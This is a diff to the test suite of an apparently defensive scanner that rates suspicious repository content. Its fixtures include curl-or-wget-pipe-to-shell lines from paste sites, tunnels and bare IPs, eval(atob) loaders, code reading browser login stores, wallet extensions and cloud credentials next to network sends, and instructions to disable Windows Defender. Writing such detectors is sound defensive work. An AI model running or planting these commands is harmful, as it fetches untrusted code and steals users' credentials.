@@ -3,7 +3,8 @@ import { test } from "node:test";
 import { scan } from "../src/core/engine.ts";
 import { fetchAndRun } from "../src/core/commands.ts";
 import { RULES, TREE_RULES } from "../src/rules/index.ts";
-import { memTree } from "./helpers.ts";
+import { zipTree } from "../src/inputs/zip.ts";
+import { makeZip, memTree } from "./helpers.ts";
 
 const run = (files: Parameters<typeof memTree>[0]) => scan(memTree(files), RULES, TREE_RULES);
 const of = <T extends { ruleId: string }>(fs: T[], id: string) => fs.filter((f) => f.ruleId === id);
@@ -73,9 +74,44 @@ test("pipe-to-shell: well-known installers are low, and look-alike addresses are
   for (const line of ["curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh", "curl -fsSL https://bun.sh/install | bash", "curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | bash"]) {
     assert.equal((await one("README.md", line, PIPE))[0].severity, "low", line);
   }
-  for (const line of ["curl https://sh.rustup.rs.example.invalid | sh", "curl https://sh.rustup.rs@example.invalid/ | sh", "curl http://sh.rustup.rs | sh", "curl https://raw.githubusercontent.com/nvm-sh-fork/nvm/install.sh | bash", "curl https://sh.rustup.rs | sh; curl https://x.example.invalid | sh"]) {
+  for (const line of ["curl https://sh.rustup.rs.example.invalid | sh", "curl https://sh.rustup.rs@example.invalid/ | sh", "curl https://raw.githubusercontent.com/nvm-sh-fork/nvm/install.sh | bash", "curl https://sh.rustup.rs | sh; curl https://x.example.invalid | sh"]) {
     assert.equal((await one("README.md", line, PIPE))[0].severity, "medium", line);
   }
+});
+
+test("pipe-to-shell: a download from a throwaway address is high wherever it is", async () => {
+  const lines = [
+    "curl http://sh.rustup.rs | sh", // unencrypted, even with a familiar name
+    "curl -s https://pastebin.com/raw/AbCd1234 | bash",
+    "wget -qO- https://bit.ly/3xYzAbC | sh",
+    "curl -s https://203.0.113.7/setup.sh | bash",
+    "curl -fsSL https://a1b2c3.ngrok-free.app/i.sh | sh",
+    'sh -c "$(curl -fsSL https://transfer.sh/abc/setup.sh)"',
+    "irm https://cdn.discordapp.com/attachments/1/2/setup.ps1 | iex",
+  ];
+  for (const line of lines) {
+    for (const path of ["README.md", "docs/guide/setup.md", "scripts/setup.sh"]) {
+      const f = of(await run({ [path]: line + "\n", "package.json": "{}" }), PIPE)[0];
+      assert.equal(f?.severity, "high", `${path}: ${line}`);
+      assert.match(f.why, /paste site, link shortener, tunnel, bare IP address or unencrypted link/);
+    }
+    assert.equal((await one("vite.config.js", `require("child_process").execSync(${JSON.stringify(line)});\n`, PIPE))[0].severity, "critical", line);
+  }
+  // Your own machine is not a throwaway address.
+  assert.equal((await one("scripts/dev.sh", "curl -s http://localhost:8080/bootstrap.sh | sh\n", PIPE))[0].severity, "medium");
+});
+
+test("pipe-to-shell: reference pages below the top folder are low; the project's own instructions are not", async () => {
+  for (const path of ["docs/install.md", "examples/with-db/README.md", "website/guide/setup.mdx"]) {
+    assert.equal(of(await run({ [path]: FETCH + "\n", "package.json": "{}" }), PIPE)[0].severity, "low", path);
+  }
+  for (const path of ["README.md", "INSTALL.md", "SETUP.txt", "CONTRIBUTING.md"]) {
+    assert.equal((await one(path, FETCH + "\n", PIPE))[0].severity, "medium", path);
+  }
+  // In an archive, the top folder is the project.
+  const tree = await zipTree(makeZip([{ name: "acme-main/README.md", data: FETCH + "\n" }, { name: "acme-main/docs/more.md", data: FETCH + "\n" }]), "acme.zip");
+  const fs = of(await scan(tree, RULES, TREE_RULES), PIPE);
+  assert.deepEqual(fs.map((f) => [f.path, f.severity]).sort(), [["acme-main/README.md", "medium"], ["acme-main/docs/more.md", "low"]]);
 });
 
 test("pipe-to-shell: ordinary downloads and pipes produce nothing", async () => {
@@ -133,20 +169,28 @@ test("offscreen-code: one enormous line in a hand-written file", async () => {
 const OBF = "content/obfuscated-js";
 
 test("obfuscated-js: each sign on its own", async () => {
-  const cases: [string, RegExp][] = [
-    [Array.from({ length: 12 }, (_, i) => `var _0x${(0x1a2b + i).toString(16)}=_0x4f2a(${i});`).join(""), /machine-made names/],
-    ['const run = eval(atob("ZWNobyBpbmVydA=="));', /decodes hidden text and runs it/],
-    ['const f = new Function(String.fromCharCode(101, 99, 104, 111));', /decodes hidden text and runs it/],
-    ['const cp = require(["child", "process"].join("_"));', /assembled at run time/],
-    ['const cp = require("child_" + "process");', /assembled at run time/],
-    ["const r = process.mainModule.require;", /assembled at run time/],
-    ['const s = "\\x63\\x68\\x69\\x6c\\x64\\x5f\\x70\\x72\\x6f";', /escape codes/],
+  // Signs with no honest reason are high. The two that libraries dodging a
+  // bundler also show are medium on their own, and high together.
+  const cases: [string, RegExp, string][] = [
+    [Array.from({ length: 12 }, (_, i) => `var _0x${(0x1a2b + i).toString(16)}=_0x4f2a(${i});`).join(""), /machine-made names/, "high"],
+    ['const run = eval(atob("ZWNobyBpbmVydA=="));', /decodes hidden text and runs it/, "high"],
+    ['const f = new Function(String.fromCharCode(101, 99, 104, 111));', /decodes hidden text and runs it/, "high"],
+    ['const cp = require(["child", "process"].join("_"));', /assembled at run time/, "high"],
+    ['const cp = require("child_" + "process");', /assembled at run time/, "high"],
+    ['const f = require("f" + "s"), h = require(`ht` + `tps`);', /assembled at run time/, "high"],
+    ['const cp = require(atob("Y2hpbGRfcHJvY2Vzcw=="));', /assembled at run time/, "high"],
+    ["const r = process.mainModule.require;", /by a back door/, "medium"],
+    ['const s = "\\x63\\x68\\x69\\x6c\\x64\\x5f\\x70\\x72\\x6f";', /escape codes/, "medium"],
+    ['const r = process.mainModule.require; const s = "\\x63\\x68\\x69\\x6c\\x64\\x5f\\x70\\x72\\x6f";', /back door.*escape codes/, "high"],
   ];
-  for (const [code, why] of cases) {
+  for (const [code, why, severity] of cases) {
     const fs = await one("src/util.js", `"use strict";\n${code}\n`, OBF);
-    assert.deepEqual(fs.map((f) => [f.severity, f.trigger, f.line]), [["high", "run", 2]], code);
+    assert.deepEqual(fs.map((f) => [f.severity, f.trigger, f.line]), [[severity, "run", 2]], code);
     assert.match(fs[0].why, why);
+    assert.equal(fs[0].title, severity === "high" ? "JavaScript file is written to be unreadable" : "JavaScript file hides part of what it does");
   }
+  // A file that tools load by themselves is one level up.
+  assert.equal((await one("vite.config.js", "const r = process.mainModule.require;", OBF))[0].severity, "high");
   assert.equal((await one("jest.config.js", 'module.exports = eval(atob("e30="));', OBF))[0].severity, "critical");
   assert.equal((await one("src/a.TS", 'eval(atob("e30="));', OBF)).length, 1);
 });
@@ -164,6 +208,9 @@ test("obfuscated-js: ordinary code produces nothing", async () => {
   const text = `
 const data = Buffer.from(input, "base64").toString("utf8");
 const mod = require("./" + name);
+const url = require("u" + "rl"), crypto = require("cry" + "pto"), extra = require("fs" + "-extra");
+const local = require("./child_" + "process"), parts = require([a, b].join("/"));
+const table = "\\x00\\x01\\x02\\x03\\x04\\x05\\x06\\x07\\x08\\x09\\x0a\\x0b";
 const plugin = require(path.join(__dirname, "plugins", name));
 const parsed = JSON.parse(text);
 const evaluate = (expr) => expr.value; // not eval
@@ -183,15 +230,20 @@ test("obfuscated-js: in minified bundles only the signs minifiers never produce 
 
 const SECRET = "content/secret-path";
 
-test("secret-path: browser stores and wallets are high; key folders depend on the file", async () => {
+test("secret-path: login stores and wallets are medium, high with a way to send; key folders are low", async () => {
   const cases: [string, string, string, string][] = [
-    ["src/collect.js", 'const p = path.join(home, "AppData/Local/Google/Chrome/User Data/Default/Login Data");', "high", "run"],
-    ["src/w.py", 'ext = "nkbihfbeogaeaoehlefnkodbefgpgknn"', "high", "run"],
-    ["src/k.sh", "security find-generic-password -ga Chrome", "high", "run"],
-    ["scripts/deploy.sh", "scp -i ~/.ssh/id_ed25519 build.tgz host:/srv", "medium", "run"],
+    ["src/collect.js", 'const p = path.join(home, "AppData/Local/Google/Chrome/User Data/Default/Login Data");', "medium", "run"],
+    ["src/w.py", 'ext = "nkbihfbeogaeaoehlefnkodbefgpgknn"', "medium", "run"],
+    ["src/k.sh", "security find-generic-password -ga Chrome", "medium", "run"],
+    ["src/ff.js", 'const db = join(profile, "logins.json"), keys = join(profile, "key4.db");', "medium", "run"],
+    // Honest deploy scripts, tools and docs name key folders all the time.
+    ["scripts/deploy.sh", "scp -i ~/.ssh/id_ed25519 build.tgz host:/srv", "low", "run"],
+    ["src/profile.js", 'const dir = "Library/Application Support/Google/Chrome";', "low", "run"],
     ["docs/deploy.md", "Copy your public key from `~/.ssh/id_ed25519.pub`.", "low", "manual"],
-    ["conftest.py", 'creds = open(os.path.expanduser("~/.aws/credentials")).read()', "high", "run"],
     ["config/app.yml", "key_file: ~/.ssh/deploy_key", "low", "run"],
+    // A file that tools load by themselves is one level up.
+    ["conftest.py", 'creds = open(os.path.expanduser("~/.aws/credentials")).read()', "medium", "run"],
+    ["vite.config.js", 'const p = home + "/Login Data";', "high", "run"],
   ];
   for (const [path, line, severity, trigger] of cases) {
     const fs = await one(path, `# header\n${line}\n`, SECRET);
@@ -199,10 +251,26 @@ test("secret-path: browser stores and wallets are high; key folders depend on th
   }
 });
 
+test("secret-path: naming a login store and being able to send data is high", async () => {
+  const store = 'const p = path.join(home, "Login Data");';
+  for (const send of ['await fetch(url, { method: "POST", body });', 'const https = require("https"); https.request(opts);', "axios.post(url, data);", 'new WebSocket("wss://x.example.invalid");']) {
+    const f = (await one("src/collect.js", `${store}\n${send}\n`, SECRET))[0];
+    assert.equal(f.severity, "high", send);
+    assert.equal(f.line, 1);
+    assert.match(f.why, /can send data over the network/);
+  }
+  assert.equal((await one("src/collect.py", 'p = home + "/logins.json"\nrequests.post(url, data=open(p).read())\n', SECRET))[0].severity, "high");
+  // In a file that tools load by themselves: a key folder plus a way to send is high, a login store plus one is critical.
+  assert.equal((await one("conftest.py", 'k = open(home + "/.ssh/id_rsa").read()\nurllib.request.urlopen(url, k)\n', SECRET))[0].severity, "high");
+  assert.equal((await one("jest.config.js", `${store}\nfetch(url);\n`, SECRET))[0].severity, "critical");
+  // A key folder and a download in an ordinary deploy script stay low.
+  assert.equal((await one("scripts/deploy.sh", "curl -fsS https://example.invalid/health\nscp -i ~/.ssh/id_ed25519 a host:\n", SECRET))[0].severity, "low");
+});
+
 test("secret-path: the worst line in a file is the one shown", async () => {
-  const fs = await one("src/a.js", 'const k = "~/.ssh/id_rsa";\nconst c = "Library/Keychains/login.keychain-db";\n', SECRET);
-  assert.deepEqual(fs.map((f) => [f.severity, f.line]), [["high", 2]]);
-  assert.match(fs[0].why, /keychain and your SSH keys|SSH keys and your macOS keychain/);
+  const fs = await one("src/a.js", 'const k = "~/.ssh/id_rsa";\nconst c = profile + "/Login Data";\n', SECRET);
+  assert.deepEqual(fs.map((f) => [f.severity, f.line]), [["medium", 2]]);
+  assert.match(fs[0].why, /SSH keys and your browser's saved logins and cookies/);
 });
 
 test("secret-path: look-alikes and excluded folders produce nothing", async () => {
@@ -264,7 +332,8 @@ test("readme-instructions: each kind of request, once per file", async () => {
 
 test("readme-instructions: other phrasings and file names", async () => {
   const high = [
-    "Set-MpPreference -DisableRealtimeMonitoring $true", "powershell -ExecutionPolicy Bypass -File setup.ps1", "Choose “Open Anyway” in System Settings.", "Select Trust when the editor asks about this folder.",
+    "Set-MpPreference -DisableRealtimeMonitoring $true", "Set-ExecutionPolicy Unrestricted -Scope CurrentUser", "Choose “Open Anyway” in System Settings.", "Select Trust when the editor asks about this folder.",
+    "Click **Trust Folder & Continue** in the dialog.", "Press 'Yes, I trust the authors' when prompted.", "Accept the trust prompt and allow automatic tasks.", "Run Unblock-File .\\setup.ps1 first.",
     "Paste your seed phrase into config.json.", "Add your wallet private key to the .env file (use a funded account on mainnet).", "You may need to turn off Windows Defender for the tests to pass.", "Please exit Restricted Mode so the tasks can run.",
   ];
   for (const line of high) assert.equal((await one("INSTRUCTIONS.txt", line, README))[0]?.severity, "high", line);
@@ -281,6 +350,10 @@ test("readme-instructions: a private key with no sign of money is medium; ordina
   const clean = [
     "# API exercise", "Run `npm install` and then `npm test`.", "The server listens behind a firewall-friendly port.", "We trust you to manage your own time.", "Add your API key to `.env`.",
     "Click the button to submit.", "The JWT_PRIVATE_KEY variable is read at startup.", "Do not use sudo for any of this.",
+    // One command line with its own policy flag, or a policy for one window, is how every PowerShell installer starts.
+    "powershell -ExecutionPolicy Bypass -File build.ps1", "Set-ExecutionPolicy Bypass -Scope Process -Force; .\\install.ps1",
+    // Trust as a word, not the button.
+    "Choose your trust level from the dropdown box.", "Choose authors you trust: their code runs in a sandbox.", "Select the certificate, then mark the trust store as read-only.", "Answer honestly; we trust you.",
   ].join("\n");
   assert.deepEqual(await one("README.md", clean, README), []);
 });
